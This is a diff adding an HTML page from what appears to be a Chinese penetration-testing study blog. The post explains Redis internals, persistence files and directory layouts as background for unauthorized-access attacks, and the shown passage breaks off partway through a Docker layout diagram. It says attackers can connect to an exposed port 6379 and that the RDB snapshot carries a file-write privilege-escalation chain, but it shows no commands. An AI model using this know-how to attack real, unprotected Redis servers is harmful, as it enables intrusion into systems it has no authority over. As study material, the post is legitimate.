@@ -1,0 +1,833 @@
+<!DOCTYPE html><html lang="zh-CN" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>Redis未授权访问及其核心机制 | choco</title><meta name="author" content="Teaaa"><meta name="copyright" content="Teaaa"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#ffffff"><meta name="description" content="这是我学过最简单的一个，不过现在终于理解内网渗透的时候提权的重要性了。  RedisRedis（Remote Dictionary Server）是一个开源的内存数据结构存储系统，用 ANSI C语音 编写的内存型键值数据库 &#x2F; 缓存系统。它把所有数据存放在内存中，因此读写速度极快，典型操作延迟在微秒级别，单实例每秒可处理超过 10 万次操作。  读写全在内存、单线程事件循环、性能极高，">
+<meta property="og:type" content="article">
+<meta property="og:title" content="Redis未授权访问及其核心机制">
+<meta property="og:url" content="http://example.com/Redis/index.html">
+<meta property="og:site_name" content="choco">
+<meta property="og:description" content="这是我学过最简单的一个，不过现在终于理解内网渗透的时候提权的重要性了。  RedisRedis（Remote Dictionary Server）是一个开源的内存数据结构存储系统，用 ANSI C语音 编写的内存型键值数据库 &#x2F; 缓存系统。它把所有数据存放在内存中，因此读写速度极快，典型操作延迟在微秒级别，单实例每秒可处理超过 10 万次操作。  读写全在内存、单线程事件循环、性能极高，">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="http://example.com/img/head.jpg">
+<meta property="article:published_time" content="2026-12-28T16:07:56.116Z">
+<meta property="article:modified_time" content="2026-12-28T17:43:14.122Z">
+<meta property="article:author" content="Teaaa">
+<meta property="article:tag" content="提权">
+<meta property="article:tag" content="中间件">
+<meta property="article:tag" content="Redis">
+<meta property="article:tag" content="未授权">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="http://example.com/img/head.jpg"><script type="application/ld+json">{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "Redis未授权访问及其核心机制",
+  "url": "http://example.com/Redis/",
+  "image": "http://example.com/img/head.jpg",
+  "datePublished": "2026-12-28T16:07:56.116Z",
+  "dateModified": "2026-12-28T17:43:14.122Z",
+  "author": [
+    {
+      "@type": "Person",
+      "name": "Teaaa",
+      "url": "http://www.baidu.com"
+    }
+  ]
+}</script><link rel="shortcut icon" href="/img/nailong.jpg"><link rel="canonical" href="http://example.com/Redis/index.html"><link rel="preconnect" href="//cdn.jsdelivr.net"/><link rel="preconnect" href="//busuanzi.ibruce.info"/><link rel="stylesheet" href="/css/index.css?v=5.7.1.260810"><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fortawesome/fontawesome-free@7.3.1/css/all.min.css"><script>
+    (() => {
+      
+    const saveToLocal = {
+      set: (key, value, ttl) => {
+        try {
+          const data = { value }
+
+          if (ttl != null) {
+            data.expiry = Date.now() + ttl * 86400000
+          }
+
+          localStorage.setItem(key, JSON.stringify(data))
+        } catch (e) {
+          console.error(e)
+        }
+      },
+      get: key => {
+        const itemStr = localStorage.getItem(key)
+        if (!itemStr) return
+
+        try {
+          const data = JSON.parse(itemStr)
+
+          if (data.expiry && Date.now() > data.expiry) {
+            localStorage.removeItem(key)
+            return
+          }
+
+          return data.value
+        } catch {
+          localStorage.removeItem(key)
+        }
+      }
+    }
+
+    const scriptCache = new Map()
+    const cssCache = new Map()
+    window.btf = {
+      saveToLocal,
+      getScript: (url, attr = {}) => {
+        if (scriptCache.has(url)) {
+          return scriptCache.get(url)
+        }
+
+        const promise = new Promise((resolve, reject) => {
+          const script = document.createElement('script')
+
+          script.src = url
+          script.async = true
+
+          for (const key in attr) {
+            script.setAttribute(key, attr[key])
+          }
+
+          script.onload = resolve
+          script.onerror = reject
+
+          document.head.appendChild(script)
+        })
+
+        scriptCache.set(url, promise)
+
+        return promise
+      },
+      getCSS: (url, id) => {
+        if (cssCache.has(url)) {
+          return cssCache.get(url)
+        }
+
+        const promise = new Promise((resolve, reject) => {
+          const link = document.createElement('link')
+
+          link.rel = 'stylesheet'
+          link.href = url
+
+          if (id) {
+            link.id = id
+          }
+
+          link.onload = resolve
+          link.onerror = reject
+
+          document.head.appendChild(link)
+        })
+
+        cssCache.set(url, promise)
+
+        return promise
+      },
+      addGlobalFn: (key, fn, name = false, parent = window) => {
+        if (!false && key.startsWith('pjax')) return
+        const globalFn = parent.globalFn || {}
+        globalFn[key] = globalFn[key] || {}
+        globalFn[key][name || Object.keys(globalFn[key]).length] = fn
+        parent.globalFn = globalFn
+      }
+    }
+  
+      
+      const metaThemeColor = document.querySelector('meta[name="theme-color"]')
+      const activateDarkMode = () => {
+        document.documentElement.dataset.theme = 'dark'
+        if (metaThemeColor !== null) {
+          metaThemeColor.setAttribute('content', '#0d0d0d')
+        }
+      }
+      const activateLightMode = () => {
+        document.documentElement.dataset.theme = 'light'
+        if (metaThemeColor !== null) {
+          metaThemeColor.setAttribute('content', '#ffffff')
+        }
+      }
+
+      btf.activateDarkMode = activateDarkMode
+      btf.activateLightMode = activateLightMode
+
+      const theme = saveToLocal.get('theme')
+    
+          theme === 'dark' ? activateDarkMode() : theme === 'light' ? activateLightMode() : null
+        
+      
+      const asideStatus = saveToLocal.get('aside-status')
+      if (asideStatus !== undefined) {
+        document.documentElement.classList.toggle('hide-aside', asideStatus === 'hide')
+      }
+    
+      
+    const detectApple = () => {
+      if (/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)) {
+        document.documentElement.classList.add('apple')
+      }
+    }
+    detectApple()
+  
+    })()
+  </script><script>const GLOBAL_CONFIG = {
+  root: '/',
+  algolia: undefined,
+  localSearch: {"path":"/search.xml","preload":true,"top_n_per_article":-1,"unescape":false,"pagination":{"enable":true,"hitsPerPage":8},"languages":{"hits_empty":"未找到符合您查询的内容：${query}","hits_stats":"共找到 ${hits} 篇文章"}},
+  translate: undefined,
+  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":false,"highlightFullpage":false,"highlightMacStyle":true},
+  copy: {
+    success: '复制成功',
+    error: '复制失败',
+    noSupport: '浏览器不支持'
+  },
+  relativeDate: {
+    homepage: false,
+    post: false
+  },
+  runtime: '',
+  dateSuffix: {
+    just: '刚刚',
+    min: '分钟前',
+    hour: '小时前',
+    day: '天前',
+    month: '个月前'
+  },
+  copyright: undefined,
+  lightbox: 'null',
+  Snackbar: undefined,
+  infinitegrid: {
+    js: 'https://cdn.jsdelivr.net/npm/@egjs/infinitegrid@4.13.0/dist/infinitegrid.min.js',
+    buttonText: '加载更多'
+  },
+  isPhotoFigcaption: false,
+  islazyloadPlugin: false,
+  isAnchor: false,
+  percent: {
+    toc: true,
+    rightside: false,
+  },
+  autoDarkmode: false
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  title: 'Redis未授权访问及其核心机制',
+  isHighlightShrink: false,
+  isToc: true,
+  pageType: 'post'
+}</script><style>
+  /* 明亮模式 */
+  #body-wrap #recent-posts > .recent-post-item,
+  #body-wrap .recent-post-item,
+  #body-wrap #aside-content .card-widget,
+  #body-wrap .layout > div:first-child:not(.recent-posts),
+  #body-wrap #nav .menus_items .menus_item .menus_item_child,
+  #body-wrap #pagination .page-number:not(.current),
+  #body-wrap #pagination .extend {
+      background: rgba(255, 255, 255, 0.95);
+      backdrop-filter: blur(2px);
+      -webkit-backdrop-filter: blur(2px);
+      border: 1px solid rgba(255, 255, 255, 0.85);
+      box-shadow: 0 8px 16px -4px rgba(138, 138, 138, 0.15);
+      transition: background 0.3s ease, border 0.3s ease, box-shadow 0.3s ease;
+  }
+  #body-wrap #pagination .page-number:not(.current):hover,
+  #body-wrap #pagination .extend:hover {
+      background: #ff7142d2;
+      border-color: #ff7142d2;
+      color: #fff;
+  }
+  /* 夜间模式 */
+  html[data-theme="dark"] #body-wrap #recent-posts > .recent-post-item,
+  html[data-theme="dark"] #body-wrap .recent-post-item,
+  html[data-theme="dark"] #body-wrap #aside-content .card-widget,
+  html[data-theme="dark"] #body-wrap .layout > div:first-child:not(.recent-posts),
+  html[data-theme="dark"] #body-wrap #nav .menus_items .menus_item .menus_item_child,
+  html[data-theme="dark"] #body-wrap #pagination .page-number:not(.current),
+  html[data-theme="dark"] #body-wrap #pagination .extend {
+      background: rgba(30, 30, 30, 0.6);
+      border: 1px solid rgba(255, 255, 255, 0.08);
+      box-shadow: 0 8px 16px -4px rgba(0, 0, 0, 0.2);
+  }
+  /*亮色模式强制文字颜色*/
+  .recent-post-item .article-title{
+    color:#111 !important;
+  }
+  .recent-post-item .article-meta-wrap,
+  .recent-post-item .content{
+      color:#222 !important;
+  }
+  /*夜间模式文字颜色*/
+  html[data-theme="dark"] .recent-post-item .article-title{
+    color:#f1f1f1 !important;
+  }
+  html[data-theme="dark"] .recent-post-item .article-meta-wrap,
+  html[data-theme="dark"] .recent-post-item .content{
+    color:#dddddd !important;
+  }
+
+  code:not(pre > code) {
+    color: #c94848 !important;  /* 深紫：#7c3aed */
+  }
+
+  
+</style>
+<meta name="generator" content="Hexo 7.3.0"></head><body><div class="bg-animation" id="web_bg" style="background-image: url(/img/dahai.jpg);"></div><div id="sidebar"><div id="menu-mask"></div><div id="sidebar-menus"><div class="avatar-img text-center"><img src="/img/head.jpg" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="site-data text-center"><a href="/archives/"><div class="headline">文章</div><div class="length-num">60</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">62</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">0</div></a></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 主页</span></a></div><div class="menus_item"><a class="site-page" href="/about/"><i class="fa-fw fas fa-user"></i><span> 关于</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fa fa-folder-open"></i><span> 归档</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fa fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/links/"><i class="fa-fw fa fa-link"></i><span> 友链</span></a></div><div class="menus_item"><a class="site-page" target="_blank" rel="noopener" href="http://www.baidu.com"><i class="fa-fw fa fa-circle"></i><span> 虫洞</span></a></div></div></div></div><div class="post" id="body-wrap"><header class="post-bg" id="page-header" style="background: transparent;"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><img class="site-icon" src="/img/yuan.png" alt="Logo"><span class="site-name">choco</span></a><a class="nav-page-title" href="/"><span class="site-name">Redis未授权访问及其核心机制</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  返回首页</span></span></a></span><div id="menus"><div id="search-button"><span class="site-page social-icon search"><i class="fas fa-search fa-fw"></i><span> 搜索</span></span></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 主页</span></a></div><div class="menus_item"><a class="site-page" href="/about/"><i class="fa-fw fas fa-user"></i><span> 关于</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fa fa-folder-open"></i><span> 归档</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fa fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/links/"><i class="fa-fw fa fa-link"></i><span> 友链</span></a></div><div class="menus_item"><a class="site-page" target="_blank" rel="noopener" href="http://www.baidu.com"><i class="fa-fw fa fa-circle"></i><span> 虫洞</span></a></div></div><div id="toggle-menu"><span class="site-page"><i class="fas fa-bars fa-fw"></i></span></div></div></nav><div id="post-info"><h1 class="post-title">Redis未授权访问及其核心机制</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">发表于</span><time class="post-meta-date-created" datetime="2026-12-28T16:07:56.116Z" title="发表于 2026-12-29 00:07:56">2026-12-29</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">更新于</span><time class="post-meta-date-updated" datetime="2026-12-28T17:43:14.122Z" title="更新于 2026-12-29 01:43:14">2026-12-29</time></span></div><div class="meta-secondline"><span class="post-meta-separator">|</span><span class="post-meta-wordcount"><i class="far fa-file-word fa-fw post-meta-icon"></i><span class="post-meta-label">总字数:</span><span class="word-count">11109</span><span class="post-meta-separator">|</span><i class="far fa-clock fa-fw post-meta-icon"></i><span class="post-meta-label">阅读时长:</span><span>45 分钟</span></span><span class="post-meta-separator">|</span><span class="post-meta-pv-cv" id="" data-flag-title=""><i class="far fa-eye fa-fw post-meta-icon"></i><span class="post-meta-label">浏览量:</span><span id="busuanzi_value_page_pv"><i class="fa-solid fa-spinner fa-spin"></i></span></span></div></div></div></header><main class="layout" id="content-inner"><div id="post"><article class="container post-content" id="article-container"><p>这是我学过最简单的一个，不过现在终于理解内网渗透的时候提权的重要性了。</p>
+<hr>
+<h1 id="Redis"><a href="#Redis" class="headerlink" title="Redis"></a>Redis</h1><p>Redis（Remote Dictionary Server）是一个开源的内存数据结构存储系统，用 ANSI C语音 编写的内存型键值<strong>数据库 &#x2F; 缓存系统</strong>。它把所有数据存放在内存中，因此读写速度极快，典型操作延迟在微秒级别，单实例每秒可处理超过 10 万次操作。</p>
+<blockquote>
+<p>读写全在内存、单线程事件循环、性能极高，所以大量 Web 站点把它放在内网或直接暴露在公网给后端程序连接。</p>
+</blockquote>
+<p>Redis 支持丰富的数据类型，包括字符串、哈希、列表、集合、有序集合、流、JSON 以及向量集合等。这些类型对应不同的业务场景：字符串用于缓存和计数器，有序集合适合排行榜，流可用于事件日志，向量集合则面向语义搜索和推荐系统。</p>
+<p>在实际应用中，Redis 主要承担以下角色：</p>
+<ul>
+<li><strong>缓存</strong>：将频繁访问的数据放在内存中，减轻数据库压力。</li>
+<li><strong>会话管理</strong>：跨节点共享用户登录状态。</li>
+<li><strong>实时分析</strong>：追踪指标和计数器。</li>
+<li><strong>消息队列</strong>：用列表或流实现轻量级任务队列。</li>
+</ul>
+<blockquote>
+<p>虽然数据主要在内存中处理，Redis 也提供 <strong>RDB</strong> 快照和 AOF 日志两种<strong>持久化方式</strong>，以便重启后恢复数据。</p>
+</blockquote>
+<hr>
+<h1 id="核心机制"><a href="#核心机制" class="headerlink" title="核心机制"></a>核心机制</h1><h2 id="基础架构与通信模型"><a href="#基础架构与通信模型" class="headerlink" title="基础架构与通信模型"></a>基础架构与通信模型</h2><p>Redis 使用 RESP 协议，TCP 通信，默认端口 6379，<strong>不是 Web 服务，原生不处理 HTTP</strong>。</p>
+<p>1、单线程模型（核心）：Redis 主线程负责命令解析、读写、键过期；网络 IO 用多路复用（epoll&#x2F;kqueue）。这里的单线程指命令执行主线程，持久化、后台任务会单独开子进程。</p>
+<p>2、<strong>客户端通信：</strong>Web 后端、redis-cli、攻击者都属于 Redis 客户端。客户端通过 TCP 连接发送 RESP 指令，Redis 服务端解析后返回结果。</p>
+<ul>
+<li>正常业务：Web 服务作为客户端，往 Redis 写缓存、读缓存、存 Session；</li>
+<li>未授权场景：攻击者直接作为客户端连接 6379，绕过 Web 程序操作数据。</li>
+</ul>
+<p>3、监听控制（bind + port）</p>
+<ul>
+<li><code>port</code>：监听端口；</li>
+<li><code>bind</code>：绑定本机 IP，控制从哪些网卡接收连接；</li>
+<li>搭配 <code>protected-mode</code>（3.2.0+）、<code>requirepass</code> &#x2F; ACL（6.0+）做访问校验。</li>
+</ul>
+<h2 id="数据存储：内存中的逻辑数据库"><a href="#数据存储：内存中的逻辑数据库" class="headerlink" title="数据存储：内存中的逻辑数据库"></a>数据存储：内存中的逻辑数据库</h2><p>Redis 启动后，数据主要存放于内存，读写速度快。在内存中：</p>
+<ul>
+<li>默认内置 16 个<strong>逻辑数据库</strong>：db0 ~ db15，用 SELECT 切换。<ul>
+<li>属于同一个 Redis 实例，共享内存、进程、配置；只是逻辑隔离，没有独立权限隔离；</li>
+<li><code>FLUSHDB</code>：清空当前库；<code>FLUSHALL</code>：清空全部库；</li>
+<li>Redis Cluster 集群模式只支持 db0，不支持多数据库。</li>
+</ul>
+</li>
+<li>支持多种数据结构：String、Hash、List、Set、ZSet 等，不是只能存简单字符串。</li>
+<li>键过期：可以给 key 设置 <code>TTL</code>，Redis 会按策略删除过期键。</li>
+</ul>
+<h2 id="持久化机制（这里后面有用）"><a href="#持久化机制（这里后面有用）" class="headerlink" title="持久化机制（这里后面有用）"></a>持久化机制（这里后面有用）</h2><p>因为内存数据断电就消失，然后持久化就是把上面内存里 db0～db15 的数据落盘备份，文件输出位置由配置项 <code>dir</code>（工作目录）决定。</p>
+<blockquote>
+<p><code>dir</code> 是操作系统文件夹，不等于数据库；<code>redis.conf</code> 是配置文本文件，和 <code>dir</code> 路径相互独立。</p>
+</blockquote>
+<p>1、RDB（快照）</p>
+<ul>
+<li>内容：某一时刻全部数据库数据的二进制快照；</li>
+<li>触发方式：自动 <code>save</code> 规则、手动 <code>SAVE</code>（阻塞）、<code>BGSAVE</code>（后台子进程）；</li>
+<li>文件：默认 <code>dump.rdb</code>，放在 <code>dir</code> 指定目录；</li>
+<li>用途：备份、重启恢复；也是未授权写文件提权链的核心载体。</li>
+</ul>
+<p>2、AOF（追加日志）</p>
+<ul>
+<li>内容：逐条记录<strong>写命令</strong>（读命令不记录），文本形式；重启时重放命令恢复数据；</li>
+<li>可配置同步策略，还有 AOF 重写压缩日志；</li>
+<li>文件：默认 <code>appendonly.aof</code>，同样放在 <code>dir</code>。</li>
+</ul>
+<p>3、两者可以同时开启；恢复优先看 AOF。</p>
+<hr>
+<h1 id="Redis-目录结构"><a href="#Redis-目录结构" class="headerlink" title="Redis 目录结构"></a>Redis 目录结构</h1><h2 id="Linux-下几个常见的目录"><a href="#Linux-下几个常见的目录" class="headerlink" title="Linux 下几个常见的目录"></a>Linux 下几个常见的目录</h2><ul>
+<li><code>/var</code> 存放程序运行过程中<strong>会变化的数据</strong>，比如日志、缓存、数据库文件、邮件队列等。Redis 的默认数据目录 <code>/var/lib/redis</code> 就属于这里，所以它适合放需要持久化、且随运行不断更新的状态文件。</li>
+<li><code>/etc</code> 存放<strong>系统级和软件的配置文件</strong>，比如 <code>redis.conf</code>、<code>nginx.conf</code>、网络配置、用户账户信息等。它通常只放配置文本，不放运行数据，所以把 Redis 的数据目录设到 <code>/etc</code> 下属于不规范做法。</li>
+<li><code>/usr</code> 存放<strong>用户态的程序和资源</strong>，包括可执行文件（<code>/usr/bin</code>）、库文件（<code>/usr/lib</code>）、头文件、文档等。它相当于系统软件的主体安装区，和程序运行时产生的数据（<code>/var</code>）以及配置（<code>/etc</code>）是分开的。</li>
+</ul>
+<h2 id="Linux-物理机环境"><a href="#Linux-物理机环境" class="headerlink" title="Linux 物理机环境"></a>Linux 物理机环境</h2><h3 id="源码编译安装（make-install）"><a href="#源码编译安装（make-install）" class="headerlink" title="源码编译安装（make install）"></a>源码编译安装（make install）</h3><ul>
+<li><strong>程序</strong>：通常是 <code>/usr/local/bin/redis-server、redis-cli</code>。</li>
+<li><strong>默认配置文件</strong>：<ul>
+<li>在源码包目录：<code>redis-xxx/redis.conf</code></li>
+<li>手动安装后一般放到：<code>/etc/redis/redis.conf</code></li>
+</ul>
+</li>
+<li><strong>默认工作目录（dir，RDB 输出目录）</strong>：源码默认就是启动时所在目录（<code>pwd</code>），很多人在配置里<strong>显式设置</strong>改成固定： <code>/var/lib/redis</code>，<ul>
+<li><strong>RDB 文件</strong>：<code>dump.rdb</code>（默认 dbfilename）</li>
+<li><strong>AOF 文件</strong>：同 dir 下 <code>appendonly.aof</code></li>
+</ul>
+</li>
+<li><strong>日志、pid 文件</strong>：一般在 <code>/var/log/redis/</code>、<code>/var/run/redis/</code></li>
+</ul>
+<h3 id="系统包管理器（apt-yum）"><a href="#系统包管理器（apt-yum）" class="headerlink" title="系统包管理器（apt &#x2F;yum）"></a>系统包管理器（apt &#x2F;yum）</h3><ul>
+<li>配置：<code>/etc/redis/redis.conf</code></li>
+<li>数据工作目录：<code>/var/lib/redis</code></li>
+<li>pid：<code>/var/run/redis/redis-server.pid</code></li>
+</ul>
+<blockquote>
+<p><code>dir</code> 是配置里的一项参数，即工作目录</p>
+</blockquote>
+<p><strong>文件结构图</strong> - Kali 物理机配置 Redis（和其他 Linux 有区别）：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br></pre></td><td class="code"><pre><span class="line">/</span><br><span class="line">├── etc/</span><br><span class="line">│   ├── redis/</span><br><span class="line">│   │   ├── redis.conf              ★ 主配置文件（110KB，完整注释版）</span><br><span class="line">│   │   └── redis-openvas.conf      (其他组件附带的配置，可忽略)</span><br><span class="line">│   ├── default/</span><br><span class="line">│   │   └── redis-server            (init 脚本用环境变量)</span><br><span class="line">│   ├── init.d/</span><br><span class="line">│   │   └── redis-server            (SysV 启动脚本)</span><br><span class="line">│   └── logrotate.d/</span><br><span class="line">│       └── redis-server            (日志轮转配置)</span><br><span class="line">├── usr/</span><br><span class="line">│   ├── bin/</span><br><span class="line">│   │   ├── redis-server</span><br><span class="line">│   │   ├── redis-cli</span><br><span class="line">│   │   ├── redis-benchmark</span><br><span class="line">│   │   ├── redis-check-rdb</span><br><span class="line">│   │   ├── redis-check-aof</span><br><span class="line">│   │   └── redis-sentinel</span><br><span class="line">│   ├── lib/systemd/system/</span><br><span class="line">│   │   ├── redis-server.service    ★ systemd 单元</span><br><span class="line">│   │   └── redis-server@.service   (多实例模板)</span><br><span class="line">│   └── share/</span><br><span class="line">│       ├── doc/redis-server/       (README、changelog、MANIFESTO)</span><br><span class="line">│       └── man/man1/redis-server.1.gz</span><br><span class="line">├── var/</span><br><span class="line">│   ├── lib/redis/                  ★ 数据目录 (redis:redis 0750)</span><br><span class="line">│   │   ├── dump.rdb                (RDB 快照，默认 dbfilename)</span><br><span class="line">│   │   └── appendonly.aof          (仅开启 appendonly 时生成)</span><br><span class="line">│   └── log/redis/                  (redis:adm 2750)</span><br><span class="line">│       └── redis-server.log        (默认 logfile)</span><br><span class="line">└── run/redis/                      ★ 运行时目录 (systemd RuntimeDirectory)</span><br><span class="line">    └── redis-server.pid            (pidfile)</span><br><span class="line"></span><br></pre></td></tr></table></figure>
+
+<p>Linux 物理机配置 Redis：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br></pre></td><td class="code"><pre><span class="line">/                                (物理机根文件系统)</span><br><span class="line">├── bin -&gt; usr/bin</span><br><span class="line">├── boot/                        (内核与引导文件)</span><br><span class="line">├── dev/  proc/  sys/            (虚拟文件系统)</span><br><span class="line">├── etc/</span><br><span class="line">│   ├── passwd, group, hosts ...</span><br><span class="line">│   ├── redis/</span><br><span class="line">│   │   └── redis.conf           ★ 主配置文件，属主 redis:redis，权限 640</span><br><span class="line">│   │                            (bind 127.0.0.1、requirepass、protected-mode yes、</span><br><span class="line">│   │                             dir /var/lib/redis、rename-command 等)</span><br><span class="line">│   ├── redis-sentinel/          (若部署哨兵：sentinel.conf)</span><br><span class="line">│   ├── systemd/system/          (redis.service / redis-sentinel.service 单元文件)</span><br><span class="line">│   └── init.d/  apt/  dpkg/ ...</span><br><span class="line">├── home/  media/  mnt/  opt/  srv/</span><br><span class="line">├── lib/  lib64/                 (系统动态库)</span><br><span class="line">├── root/                        (root 家目录；.ssh 权限 700)</span><br><span class="line">├── run/</span><br><span class="line">│   └── redis/</span><br><span class="line">│       └── redis-server.pid     ★ 运行期 PID 文件（由 systemd 或 pidfile 配置生成）</span><br><span class="line">├── tmp/                         (1777，不放 Redis 持久化数据)</span><br><span class="line">├── usr/</span><br><span class="line">│   ├── bin/</span><br><span class="line">│   │   ├── redis-server         ★ 服务端二进制（包管理器安装）</span><br><span class="line">│   │   ├── redis-cli</span><br><span class="line">│   │   ├── redis-benchmark</span><br><span class="line">│   │   ├── redis-check-rdb</span><br><span class="line">│   │   ├── redis-check-aof</span><br><span class="line">│   │   └── redis-sentinel -&gt; redis-server</span><br><span class="line">│   ├── sbin/</span><br><span class="line">│   ├── lib/</span><br><span class="line">│   ├── share/</span><br><span class="line">│   │   └── doc/redis/           (文档、示例配置)</span><br><span class="line">│   └── local/                   (源码编译安装时才用，包管理器安装通常为空)</span><br><span class="line">└── var/</span><br><span class="line">    ├── lib/</span><br><span class="line">    │   └── redis/               ★ 数据目录，属主 redis:redis，权限 750</span><br><span class="line">    │       ├── dump.rdb         (RDB 快照)</span><br><span class="line">    │       └── appendonly.aof   (仅开启 AOF 时存在)</span><br><span class="line">    ├── log/</span><br><span class="line">    │   └── redis/</span><br><span class="line">    │       └── redis-server.log ★ 日志文件（logfile 配置指向此处）</span><br><span class="line">    ├── run/                     (部分发行版 PID 放这里)</span><br><span class="line">    ├── backups/  cache/  spool/  tmp/ ...</span><br><span class="line">    └── (apt/dpkg 等系统数据)</span><br></pre></td></tr></table></figure>
+
+<blockquote>
+<p><strong>基本一致的部分</strong></p>
+<ul>
+<li><strong>配置</strong>：<code>/etc/redis/redis.conf</code> 存在，是完整注释版（110KB），与标准布局相同。</li>
+<li><strong>二进制</strong>：<code>/usr/bin/redis-server</code> 等，位置一致。</li>
+<li><strong>数据</strong>：<code>/var/lib/redis/dump.rdb</code>、<code>appendonly.aof</code>，属主 <code>redis:redis</code> 权限 <code>0750</code>，一致。</li>
+<li><strong>日志</strong>：<code>/var/log/redis/redis-server.log</code>，一致。</li>
+<li><strong>PID</strong>：<code>/run/redis/redis-server.pid</code>，一致。</li>
+</ul>
+</blockquote>
+<h2 id="Docker-环境（容器内视角）："><a href="#Docker-环境（容器内视角）：" class="headerlink" title="Docker 环境（容器内视角）："></a>Docker 环境（容器内视角）：</h2><ul>
+<li>程序：<code>/usr/local/bin/redis-server</code></li>
+<li>默认配置文件位置：官方镜像默认不自带一份常驻 <code>redis.conf</code>，默认直接用启动参数内置默认值；<ul>
+<li>如果挂载了外部配置：挂载到容器内，常见路径 <code>/etc/redis/redis.conf</code></li>
+<li>部分 Vulhub 自己内置一份：<code>/etc/redis/redis.conf</code></li>
+</ul>
+</li>
+<li><strong>默认 dir（持久化工作目录）</strong>：<code>/data</code>（官方镜像默认）<ul>
+<li>RDB：<code>/data/dump.rdb</code></li>
+<li>AOF：<code>/data/appendonly.aof</code></li>
+</ul>
+</li>
+<li>临时目录：<code>/tmp</code>（容器级的文件，但与主机隔离）</li>
+</ul>
+<blockquote>
+<p>Docker 容器里面的 <code>/tmp</code> 是 Linux 系统的 <code>/tmp</code> 吗？</p>
+<p><strong>默认不是。</strong> Docker 容器有自己独立的文件系统视图（通过 Mount Namespace 隔离），容器里的 <code>/tmp</code> 默认是容器镜像层或容器可写层的一部分，和宿主机的 <code>/tmp</code> 是两个文件系统。</p>
+<p>容器运行时可以决定 <code>/tmp</code> 是 tmpfs（内存盘）还是磁盘路径，这取决于运行时配置。只有在<strong>显式用 <code>-v /tmp:/tmp</code> 之类的方式把宿主机 <code>/tmp</code> 绑定挂载进容器</strong>时，容器里的 <code>/tmp</code> 才会和宿主机共享。否则，容器内写入 <code>/tmp</code> 的文件只存在于容器自己的文件系统里，宿主机看不到（除非通过 <code>docker cp</code> 或卷挂载导出）。</p>
+</blockquote>
+<p>Docker 下的的目录结构示意图：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span 